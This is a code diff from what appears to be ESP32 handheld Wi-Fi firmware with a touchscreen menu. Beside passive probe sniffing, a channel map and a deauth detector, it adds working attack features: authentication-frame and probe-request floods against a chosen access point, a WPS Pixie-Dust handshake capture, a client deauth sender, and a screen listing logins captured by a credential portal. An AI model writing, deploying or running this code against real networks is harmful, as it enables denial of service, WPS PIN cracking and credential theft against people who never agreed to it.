+  if (type != WIFI_PKT_MGMT) return;
+  const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
+  const uint8_t *f = pkt->payload;
+  int len = pkt->rx_ctrl.sig_len;
+  if (len < 24) return;
+  uint8_t st = (f[0] >> 4) & 0x0F;
+  if (st != 10 && st != 12) return;              // disassoc / deauth
+
+  portENTER_CRITICAL_ISR(&gReconMux);
+  if (st == 12) gDeauthCount++;
+  else gDisassocCount++;
+  IdsEvent &e = gIds[gIdsTotal % 8];
+  memcpy(e.dst, f + 4, 6);
+  memcpy(e.src, f + 10, 6);
+  e.ch = pkt->rx_ctrl.channel;
+  e.kind = st;
+  e.at = millis();
+  gIdsTotal++;
+  portEXIT_CRITICAL_ISR(&gReconMux);
+}
+
+void reconStart(wifi_promiscuous_filter_t filter, wifi_promiscuous_cb_t cb) {
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_filter(&filter);
+  esp_wifi_set_promiscuous_rx_cb(cb);
+  esp_wifi_set_promiscuous(true);
+}
+
+void reconStop() {
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(nullptr);
+}
+}  // namespace
+
+void probeSniff(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  portENTER_CRITICAL(&gReconMux);
+  gProbeCount = 0;
+  gProbeFrames = 0;
+  memset(gProbes, 0, sizeof(gProbes));
+  portEXIT_CRITICAL(&gReconMux);
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(100);
+  wifi_promiscuous_filter_t flt = {};
+  flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+  reconStart(flt, probeCb);
+
+  uint32_t start = millis();
+  uint32_t lastDraw = 0;
+  uint8_t hop = 1;
+
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+    if (millis() - start > 150) {
+      start = millis();
+      hop = (hop >= 13) ? 1 : hop + 1;
+      esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
+    }
+
+    if (millis() - lastDraw > 400) {
+      lastDraw = millis();
+      int n;
+      uint32_t frames;
+      portENTER_CRITICAL(&gReconMux);
+      n = gProbeCount;
+      frames = gProbeFrames;
+      portEXIT_CRITICAL(&gReconMux);
+
+      t.fillScreen(C_BG);
+      ui.header("PROBE SNIFF", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_GREEN, C_BG);
+      char head[48];
+      snprintf(head, sizeof(head), "%d devices  %lu probes", n,
+               (unsigned long)frames);
+      t.drawString(head, 10, 38, 1);
+
+      int top = 52;
+      int rowH = 22;
+      int rows = (H - top - FOOTER_H - 2) / rowH;
+      for (int i = 0; i < n && i < rows; i++) {
+        ProbeDev &d = gProbes[i];
+        int y = top + i * rowH;
+        t.fillRect(0, y, W, rowH - 1, (i & 1) ? C_PANEL : C_BG);
+        char mac[20];
+        snprintf(mac, sizeof(mac), "%02X:%02X:%02X:%02X:%02X:%02X",
+                 d.mac[0], d.mac[1], d.mac[2], d.mac[3], d.mac[4], d.mac[5]);
+        t.setTextColor(C_AMBER, (i & 1) ? C_PANEL : C_BG);
+        t.drawString(mac, 8, y + 6, 1);
+        char ss[28];
+        ui.textFit(d.ssid[0] ? d.ssid : "<wild>", ss, sizeof(ss), W - 132, 1);
+        t.setTextColor(C_TEXT, (i & 1) ? C_PANEL : C_BG);
+        t.drawString(ss, 124, y + 6, 1);
+        t.setTextDatum(TR_DATUM);
+        t.setTextColor(d.rssi > -65 ? C_GOOD : (d.rssi > -80 ? C_AMBER : C_BAD),
+                       (i & 1) ? C_PANEL : C_BG);
+        char rb[8];
+        snprintf(rb, sizeof(rb), "%d", d.rssi);
+        t.drawString(rb, W - 8, y + 6, 1);
+        t.setTextDatum(TL_DATUM);
+      }
+      if (n == 0) {
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("listening... phones probe constantly", 10, 70, 1);
+      }
+      t.setTextColor(C_MUTED, C_BG);
+      char foot[40];
+      snprintf(foot, sizeof(foot), "hop ch%d", hop);
+      t.drawString(foot, 10, H - FOOTER_H - 12, 1);
+      ui.footer("TAP / BOOT = BACK");
+    }
+    delay(4);
+  }
+
+  reconStop();
+  while (digitalRead(0) == LOW) delay(10);
+  WiFi.mode(WIFI_OFF);
+}
+
+void channelMap(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  portENTER_CRITICAL(&gReconMux);
+  for (int i = 0; i < 14; i++) gChFrames[i] = 0;
+  portEXIT_CRITICAL(&gReconMux);
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(100);
+  wifi_promiscuous_filter_t flt = {};
+  flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+  reconStart(flt, chanCb);
+
+  uint32_t hopAt = millis();
+  uint32_t drawAt = 0;
+  uint8_t hop = 1;
+
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+    if (millis() - hopAt > 130) {
+      hopAt = millis();
+      hop = (hop >= 13) ? 1 : hop + 1;
+      esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
+    }
+
+    if (millis() - drawAt > 350) {
+      drawAt = millis();
+      uint32_t counts[14];
+      uint32_t total = 0;
+      portENTER_CRITICAL(&gReconMux);
+      memcpy(counts, (const void *)gChFrames, sizeof(counts));
+      portEXIT_CRITICAL(&gReconMux);
+      for (int i = 1; i <= 13; i++) total += counts[i];
+
+      t.fillScreen(C_BG);
+      ui.header("CHANNEL MAP", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      char head[40];
+      snprintf(head, sizeof(head), "frames %lu  ch%d", (unsigned long)total, hop);
+      t.drawString(head, 10, 36, 1);
+
+      uint32_t peak = 1;
+      for (int i = 1; i <= 13; i++) if (counts[i] > peak) peak = counts[i];
+
+      const int baseY = H - FOOTER_H - 22;
+      const int maxH = baseY - 58;
+      const int bw = 18;
+      const int gap = (W - 20 - 13 * bw) / 12;
+      for (int i = 1; i <= 13; i++) {
+        int x = 10 + (i - 1) * (bw + gap);
+        int h = (int)((counts[i] * (uint32_t)maxH) / peak);
+        if (h < 1 && counts[i]) h = 1;
+        t.fillRect(x, baseY - h, bw, h, i == hop ? C_AMBER : C_GREEN);
+        t.setTextDatum(TC_DATUM);
+        t.setTextColor(i == hop ? C_AMBER : C_MUTED, C_BG);
+        char lb[4];
+        snprintf(lb, sizeof(lb), "%d", i);
+        t.drawString(lb, x + bw / 2, baseY + 3, 1);
+      }
+      t.drawFastHLine(8, baseY, W - 16, C_PANEL2);
+      ui.footer("TAP / BOOT = BACK");
+    }
+    delay(3);
+  }
+
+  reconStop();
+  while (digitalRead(0) == LOW) delay(10);
+  WiFi.mode(WIFI_OFF);
+}
+
+void deauthIds(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  portENTER_CRITICAL(&gReconMux);
+  gDeauthCount = 0;
+  gDisassocCount = 0;
+  gIdsTotal = 0;
+  memset(gIds, 0, sizeof(gIds));
+  portEXIT_CRITICAL(&gReconMux);
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(100);
+  wifi_promiscuous_filter_t flt = {};
+  flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+  reconStart(flt, idsCb);
+
+  uint32_t hopAt = millis();
+  uint32_t drawAt = 0;
+  uint32_t lastTotal = 0;
+  uint8_t hop = 1;
+  bool flash = false;
+
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+    if (millis() - hopAt > 130) {
+      hopAt = millis();
+      hop = (hop >= 13) ? 1 : hop + 1;
+      esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
+    }
+
+    if (millis() - drawAt > 300) {
+      drawAt = millis();
+      uint32_t de, dis;
+      int total;
+      IdsEvent ev[8];
+      portENTER_CRITICAL(&gReconMux);
+      de = gDeauthCount;
+      dis = gDisassocCount;
+      total = gIdsTotal;
+      memcpy(ev, (const void *)gIds, sizeof(ev));
+      portEXIT_CRITICAL(&gReconMux);
+
+      if (total != (int)lastTotal) {
+        flash = true;
+        lastTotal = total;
+      }
+
+      t.fillScreen(C_BG);
+      ui.header("DEAUTH IDS", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      char head[40];
+      snprintf(head, sizeof(head), "listening  ch%d", hop);
+      t.drawString(head, 10, 36, 1);
+
+      t.setTextColor(flash ? C_BAD : C_GREEN, C_BG);
+      char line[40];
+      snprintf(line, sizeof(line), "DEAUTH     %lu", (unsigned long)de);
+      t.drawString(line, 12, 54, 2);
+      t.setTextColor(C_AMBER, C_BG);
+      snprintf(line, sizeof(line), "DISASSOC   %lu", (unsigned long)dis);
+      t.drawString(line, 12, 80, 2);
+
+      int n = total < 8 ? total : 8;
+      int top = 112;
+      for (int k = 0; k < n; k++) {
+        int idx = (total - 1 - k) % 8;
+        if (idx < 0) idx += 8;
+        IdsEvent &e = ev[idx];
+        int y = top + k * 15;
+        char lb[44];
+        snprintf(lb, sizeof(lb), "%02X%02X>%02X%02X %s ch%u",
+                 e.src[0], e.src[1], e.dst[0], e.dst[1],
+                 e.kind == 12 ? "deauth" : "disas", e.ch);
+        t.setTextColor(e.kind == 12 ? C_TEXT : C_MUTED, C_BG);
+        t.drawString(lb, 10, y + 2, 1);
+      }
+      if (n == 0) {
+        t.setTextColor(C_MUTED, C_BG);
+        t.drawString("no deauth frames yet", 10, top + 2, 1);
+      }
+      flash = false;
+      ui.footer("TAP / BOOT = BACK");
+    }
+    delay(3);
+  }
+
+  reconStop();
+  while (digitalRead(0) == LOW) delay(10);
+  WiFi.mode(WIFI_OFF);
+}
+
+void savedLogins(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  for (;;) {
+    Preferences p;
+    p.begin("cydsavedLogins", false);
+    String log = p.getString("log", "");
+    p.end();
+
+    t.fillScreen(C_BG);
+    ui.header("SAVED LOGINS", true);
+
+    if (log.length() == 0) {
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("nothing captured yet", 12, 64, 2);
+      t.setTextColor(C_TEXT, C_BG);
+      t.drawString("portal + credential test save here", 12, 96, 1);
+      ui.footer("BOOT = BACK");
+      int x, y;
+      ui.waitTap(x, y, true);
+      return;
+    }
+
+    String lines[10];
+    int n = 0;
+    int end = log.length();
+    while (end > 0 && n < 10) {
+      int start = log.lastIndexOf('\n', end - 1);
+      String line = log.substring(start + 1, end);
+      if (line.length()) lines[n++] = line;
+      if (start < 0) break;
+      end = start;
+    }
+
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_MUTED, C_BG);
+    char cnt[32];
+    snprintf(cnt, sizeof(cnt), "%d saved - newest first", n);
+    t.drawString(cnt, 12, 38, 1);
+
+    int y = 54;
+    for (int i = 0; i < n; i++) {
+      char buf[64];
+      ui.textFit(lines[i].c_str(), buf, sizeof(buf), W - 24, 1);
+      t.setTextColor(i == 0 ? C_AMBER : C_TEXT, C_BG);
+      t.drawString(buf, 12, y, 1);
+      y += 16;
+    }
+
+    ui.footer("TAP = CLEAR ALL      < = BACK");
+    int x, ytap;
+    bool got = ui.waitTap(x, ytap, true);
+    if (!got || (x < 48 && ytap < HEADER_H)) return;
+
+    static const char *opts[] = {"KEEP", "CLEAR ALL"};
+    int c = ui.menu("CLEAR LOG?", opts, 2, true);
+    if (c == 1) {
+      Preferences q;
+      q.begin("cydsavedLogins", false);
+      q.remove("log");
+      q.end();
+      t.fillScreen(C_BG);
+      ui.header("SAVED LOGINS", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_GOOD, C_BG);
+      t.drawString("cleared.", 12, 64, 2);
+      delay(700);
+    }
+  }
+}
+
+
+// ---------------------------------------------------------------------------
+// Frame load tests: authentication and probe-request bursts
+// ---------------------------------------------------------------------------
+namespace {
+uint16_t gLoadSeq = 0;
+
+void randomMac(uint8_t *m) {
+  for (int i = 0; i < 6; i++) m[i] = (uint8_t)esp_random();
+  m[0] = (m[0] & 0xFE) | 0x02;  // locally administered, unicast
+}
+
+void sendAuthFrame(const uint8_t *ap) {
+  uint8_t f[30] = {0};
+  f[0] = 0xB0;  // authentication
+  f[1] = 0x00;
+  memset(f + 4, 0xFF, 6);
+  randomMac(f + 10);
+  memcpy(f + 16, ap, 6);
+  f[22] = gLoadSeq >> 8;
+  f[23] = gLoadSeq & 0xFF;
+  gLoadSeq += 0x10;
+  f[24] = 0x00; f[25] = 0x00;  // open system
+  f[26] = 0x01; f[27] = 0x00;  // transaction seq 1
+  f[28] = 0x00; f[29] = 0x00;  // status 0
+  esp_wifi_80211_tx(WIFI_IF_STA, f, sizeof(f), false);
+}
+
+void sendProbeFrame() {
+  uint8_t f[40] = {0};
+  f[0] = 0x40;  // probe request
+  f[1] = 0x00;
+  memset(f + 4, 0xFF, 6);
+  randomMac(f + 10);
+  memset(f + 16, 0xFF, 6);
+  f[22] = gLoadSeq >> 8;
+  f[23] = gLoadSeq & 0xFF;
+  gLoadSeq += 0x10;
+  f[24] = 0x00; f[25] = 0x04;  // SSID IE, len 4
+  f[26] = 'N'; f[27] = 'U'; f[28] = 'L'; f[29] = 'L';
+  f[30] = 0x01; f[31] = 0x02;  // rates
+  f[32] = 0x82; f[33] = 0x84;
+  f[34] = 0x03; f[35] = 0x01; f[36] = 0x01;  // DS param
+  esp_wifi_80211_tx(WIFI_IF_STA, f, 37, false);
+}
+}  // namespace
+
+void authLoad(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  Net nets[24];
+  t.fillScreen(C_BG);
+  ui.header("AUTH LOAD", true);
+  t.setTextDatum(TL_DATUM);
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("scanning...", 12, 48, 2);
+  int n = scanNets(nets, 24);
+  if (n <= 0) {
+    t.setTextColor(C_BAD, C_BG);
+    t.drawString("no networks", 12, 60, 2);
+    ui.footer("BOOT = BACK");
+    int x, y;
+    ui.waitTap(x, y, true);
+    return;
+  }
+  int sel = selectNetwork(ui, nets, n, "TEST TARGET");
+  if (sel < 0) return;
+
+  uint8_t ap[6];
+  memcpy(ap, nets[sel].bssid, 6);
+  uint8_t ch = nets[sel].ch;
+  String ssid = nets[sel].ssid;
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(100);
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+
+  uint32_t sent = 0;
+  uint32_t last = millis();
+  uint32_t lastDraw = 0;
+  uint32_t start = millis();
+
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+    for (int i = 0; i < 40; i++) {
+      sendAuthFrame(ap);
+      sent++;
+    }
+    if (millis() - lastDraw > 250) {
+      lastDraw = millis();
+      t.fillRect(0, HEADER_H, W, H - HEADER_H - FOOTER_H, C_BG);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("TARGET", 12, 38, 1);
+      t.setTextColor(C_TEXT, C_BG);
+      char sb[40];
+      ui.textFit(ssid.c_str(), sb, sizeof(sb), W - 24, 2);
+      t.drawString(sb, 12, 50, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("CHANNEL", 12, 76, 1);
+      t.setTextColor(C_GREEN, C_BG);
+      char cb[16];
+      snprintf(cb, sizeof(cb), "%u", ch);
+      t.drawString(cb, 12, 88, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("AUTH FRAMES", 12, 116, 1);
+      t.setTextColor(C_AMBER, C_BG);
+      char fb[24];
+      snprintf(fb, sizeof(fb), "%lu", (unsigned long)sent);
+      t.drawString(fb, 12, 128, 3);
+      uint32_t secs = (millis() - start) / 1000;
+      t.setTextColor(C_MUTED, C_BG);
+      snprintf(fb, sizeof(fb), "%lu/s  %lus", (unsigned long)(sent / (secs ? secs : 1)),
+               (unsigned long)secs);
+      t.drawString(fb, 12, 160, 1);
+      ui.footer("TAP / BOOT = STOP");
+    }
+    delay(1);
+  }
+  WiFi.mode(WIFI_OFF);
+  (void)last;
+  while (digitalRead(0) == LOW) delay(10);
+}
+
+void probeLoad(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(120);
+  esp_wifi_set_channel(6, WIFI_SECOND_CHAN_NONE);
+
+  uint32_t sent = 0;
+  uint32_t lastDraw = 0;
+  uint32_t start = millis();
+  uint8_t hop = 1;
+  uint32_t hopAt = millis();
+
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+    for (int i = 0; i < 30; i++) {
+      sendProbeFrame();
+      sent++;
+    }
+    if (millis() - hopAt > 200) {
+      hopAt = millis();
+      hop = (hop >= 13) ? 1 : hop + 1;
+      esp_wifi_set_channel(hop, WIFI_SECOND_CHAN_NONE);
+    }
+    if (millis() - lastDraw > 250) {
+      lastDraw = millis();
+      t.fillScreen(C_BG);
+      ui.header("PROBE LOAD", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("PROBE REQUESTS", 12, 44, 1);
+      t.setTextColor(C_AMBER, C_BG);
+      char fb[24];
+      snprintf(fb, sizeof(fb), "%lu", (unsigned long)sent);
+      t.drawString(fb, 12, 56, 3);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("CHANNEL", 12, 100, 1);
+      t.setTextColor(C_GREEN, C_BG);
+      snprintf(fb, sizeof(fb), "%u", hop);
+      t.drawString(fb, 12, 112, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("random MAC + random SSID", 12, 150, 1);
+      ui.footer("TAP / BOOT = STOP");
+    }
+    delay(1);
+  }
+  WiFi.mode(WIFI_OFF);
+  (void)start;
+  while (digitalRead(0) == LOW) delay(10);
+}
+
+// ---------------------------------------------------------------------------
+// WPS Pixie: enrollee handshake capture (M1-M8 + registrar public key)
+// ---------------------------------------------------------------------------
+namespace {
+portMUX_TYPE gPixieMux = portMUX_INITIALIZER_UNLOCKED;
+
+struct PixieData {
+  volatile uint32_t frames;
+  volatile uint8_t seen;      // bit (msg-1) for M1..M8
+  volatile uint8_t lastMsg;
+  volatile int pkLen;
+  volatile int authLen;
+  volatile int enLen;
+  volatile int rnLen;
+  uint8_t pk[192];
+  uint8_t auth[8];
+  uint8_t en[16];
+  uint8_t rn[16];
+};
+PixieData gPixie;
+
+void pixieTake(uint8_t id, const uint8_t *val, int len) {
+  if (id == 0x103C && len > 0) {                 // registrar public key
+    int c = len > 192 ? 192 : len;
+    memcpy(gPixie.pk, val, c);
+    gPixie.pkLen = c;
+  } else if (id == 0x1005 && len > 0) {          // auth type
+    int c = len > 8 ? 8 : len;
+    memcpy(gPixie.auth, val, c);
+    gPixie.authLen = c;
+  } else if (id == 0x101A && len == 16) {        // enrollee nonce
+    memcpy(gPixie.en, val, 16);
+    gPixie.enLen = 16;
+  } else if (id == 0x101B && len == 16) {        // registrar nonce
+    memcpy(gPixie.rn, val, 16);
+    gPixie.rnLen = 16;
+  }
+}
+
+void IRAM_ATTR pixieCb(void *buf, wifi_promiscuous_pkt_type_t type) {
+  if (type != WIFI_PKT_DATA) return;
+  const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
+  const uint8_t *f = pkt->payload;
+  int len = pkt->rx_ctrl.sig_len;
+  if (len < 36) return;
+  if ((f[0] & 0x0C) != 0x08) return;             // data
+  int hdr = 24;
+  if (f[0] & 0x80) hdr += 2;                     // QoS
+  if (len < hdr + 8 + 4) return;
+  const uint8_t *llc = f + hdr;
+  if (llc[0] != 0xAA || llc[1] != 0xAA || llc[6] != 0x88 || llc[7] != 0x8E)
+    return;
+  const uint8_t *eap = llc + 8;
+  if (eap[1] != 3) return;                       // EAP packet
+  const uint8_t *wsc = eap + 4;
+  if (wsc[0] != 0xFE || wsc[4] != 0x00 || wsc[5] != 0x37 || wsc[6] != 0x2A)
+    return;
+  const uint8_t *tlv = wsc + 11;
+  int end = hdr + 8 + 4 + (int)((eap[2] << 8) | eap[3]);
+  if (end > len) end = len;
+
+  portENTER_CRITICAL_ISR(&gPixieMux);
+  gPixie.frames++;
+  int pos = (int)(tlv - f);
+  uint8_t msg = 0;
+  while (pos + 4 <= end) {
+    uint16_t id = ((uint16_t)f[pos] << 8) | f[pos + 1];
+    int alen = ((int)f[pos + 2] << 8) | f[pos + 3];
+    const uint8_t *val = f + pos + 4;
+    if (pos + 4 + alen > end) break;
+    if (id == 0x1022 && alen >= 1) msg = val[0];
+    else pixieTake((uint8_t)id, val, alen);
+    pos += 4 + alen;
+  }
+  if (msg >= 4 && msg <= 11) {
+    gPixie.seen |= (1u << (msg - 4));
+    gPixie.lastMsg = msg;
+  }
+  portEXIT_CRITICAL_ISR(&gPixieMux);
+}
+}  // namespace
+
+void wpsPixie(UI &ui) {
+  TFT_eSPI &t = ui.tft();
+  int W = t.width();
+  int H = t.height();
+
+  // Reuse the WPS scan collector.
+  portENTER_CRITICAL(&gWpsMux);
+  gWpsFound = 0;
+  memset(gWps, 0, sizeof(gWps));
+  portEXIT_CRITICAL(&gWpsMux);
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(120);
+
+  t.fillScreen(C_BG);
+  ui.header("WPS CAPTURE", true);
+  t.setTextDatum(TL_DATUM);
+  t.setTextColor(C_MUTED, C_BG);
+  t.drawString("scanning for WPS...", 12, 48, 1);
+
+  wifi_promiscuous_filter_t flt;
+  flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+  esp_wifi_set_promiscuous_filter(&flt);
+  esp_wifi_set_promiscuous_rx_cb(wpsSniffer);
+  esp_wifi_set_promiscuous(true);
+  uint32_t start = millis();
+  while (millis() - start < 9000 && digitalRead(0) == HIGH) {
+    int ch = 1 + ((millis() - start) / 500) % 13;
+    esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+    delay(40);
+  }
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(nullptr);
+
+  WpsAp results[24];
+  int count;
+  portENTER_CRITICAL(&gWpsMux);
+  count = gWpsFound;
+  memcpy(results, gWps, sizeof(WpsAp) * count);
+  portEXIT_CRITICAL(&gWpsMux);
+
+  if (count == 0) {
+    t.fillScreen(C_BG);
+    ui.header("WPS CAPTURE", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_BAD, C_BG);
+    t.drawString("No WPS APs found.", 12, 60, 2);
+    ui.footer("BOOT = BACK");
+    int x, y;
+    ui.waitTap(x, y, true);
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
+
+  const char *labels[24];
+  for (int i = 0; i < count; i++) labels[i] = results[i].ssid[0] ? results[i].ssid : "(hidden)";
+  int sel = ui.menu("PIXIE TARGET", labels, count, true);
+  if (sel < 0) {
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
+
+  uint8_t ch = results[sel].ch;
+  String ssid = labels[sel];
+  uint8_t bssid[6];
+  memcpy(bssid, results[sel].bssid, 6);
+
+  portENTER_CRITICAL(&gPixieMux);
+  memset(&gPixie, 0, sizeof(gPixie));
+  portEXIT_CRITICAL(&gPixieMux);
+
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(100);
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+
+  esp_wps_config_t cfg = WPS_CONFIG_INIT_DEFAULT(WPS_TYPE_PIN);
+  bool wpsOk = (esp_wifi_wps_enable(&cfg) == ESP_OK);
+  esp_err_t st = esp_wifi_wps_start(0);
+
+  delay(60);
+  wifi_promiscuous_filter_t df;
+  df.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA;
+  esp_wifi_set_promiscuous_filter(&df);
+  esp_wifi_set_promiscuous_rx_cb(pixieCb);
+  esp_wifi_set_promiscuous(true);
+
+  uint32_t began = millis();
+  uint32_t lastDraw = 0;
+  while (digitalRead(0) == HIGH) {
+    if (ui.touch().pressed()) {
+      while (ui.touch().pressed()) delay(5);
+      break;
+    }
+    if (millis() - began > 60000) break;
+
+    if (millis() - lastDraw > 350) {
+      lastDraw = millis();
+      uint32_t frames;
+      uint8_t seen, lastMsg;
+      int pkLen;
+      uint8_t pk[16];
+      portENTER_CRITICAL(&gPixieMux);
+      frames = gPixie.frames;
+      seen = gPixie.seen;
+      lastMsg = gPixie.lastMsg;
+      pkLen = gPixie.pkLen;
+      memcpy(pk, gPixie.pk, 16);
+      portEXIT_CRITICAL(&gPixieMux);
+
+      t.fillScreen(C_BG);
+      ui.header("WPS CAPTURE", true);
+      t.setTextDatum(TL_DATUM);
+      t.setTextColor(C_MUTED, C_BG);
+      char sb[40];
+      ui.textFit(ssid.c_str(), sb, sizeof(sb), W - 24, 2);
+      t.setTextColor(C_TEXT, C_BG);
+      t.drawString(sb, 12, 38, 2);
+      t.setTextColor(C_MUTED, C_BG);
+      char lb[40];
+      snprintf(lb, sizeof(lb), "ch%u  %lums", ch, (unsigned long)(millis() - began));
+      t.drawString(lb, 12, 62, 1);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("EAPOL", 12, 84, 1);
+      t.setTextColor(C_GREEN, C_BG);
+      snprintf(lb, sizeof(lb), "%lu frames", (unsigned long)frames);
+      t.drawString(lb, 12, 96, 2);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("MESSAGES", 12, 124, 1);
+      char ms[24];
+      int p = 0;
+      for (int m = 0; m < 8; m++) {
+        if (seen & (1u << m)) ms[p++] = '1' + m;
+        else ms[p++] = '-';
+      }
+      ms[p] = 0;
+      t.setTextColor(C_AMBER, C_BG);
+      t.drawString(ms, 12, 136, 2);
+
+      t.setTextColor(C_MUTED, C_BG);
+      t.drawString("REGISTRAR PUBKEY", 12, 164, 1);
+      char hex[40] = "";
+      if (pkLen > 0) {
+        for (int i = 0; i < 8; i++) {
+          char b[4];
+          snprintf(b, sizeof(b), "%02X", pk[i]);
+          strcat(hex, b);
+        }
+        strcat(hex, "..");
+      } else {
+        strcpy(hex, "waiting for M2");
+      }
+      t.setTextColor(C_GREEN, C_BG);
+      t.drawString(hex, 12, 176, 1);
+
+      ui.footer(st == ESP_OK ? "TAP / BOOT = STOP" : "WPS START FAILED");
+    }
+    delay(4);
+  }
+
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(nullptr);
+  esp_wifi_wps_disable();
+  if (wpsOk) esp_wifi_wps_disable();
+  WiFi.mode(WIFI_OFF);
+  while (digitalRead(0) == LOW) delay(10);
+}
+
+
+// Sniffer bridge used by the phone dashboard.
+void sniffStart(const uint8_t *ap, uint8_t ch) {
+  startClientSniff(ap != nullptr, ap, ch);
+}
+
+void sniffStop() { stopClientSniff(); }
+
+int sniffCopy(ClientRef *out, int max) {
+  ClientInfo tmp[80];
+  int n = copyClients(tmp, 80);
+  if (n > max) n = max;
+  memcpy(out, tmp, (size_t)n * sizeof(ClientInfo));
+  return n;
+}
+
+void sendDeauth(const ClientRef &c) {
+  static uint16_t seq;
+  uint16_t s = seq++;
+  sendDeauthBurst(c.mac, c.ap, c.ch, s);
+}
+
+}  // namespace wifi_tests
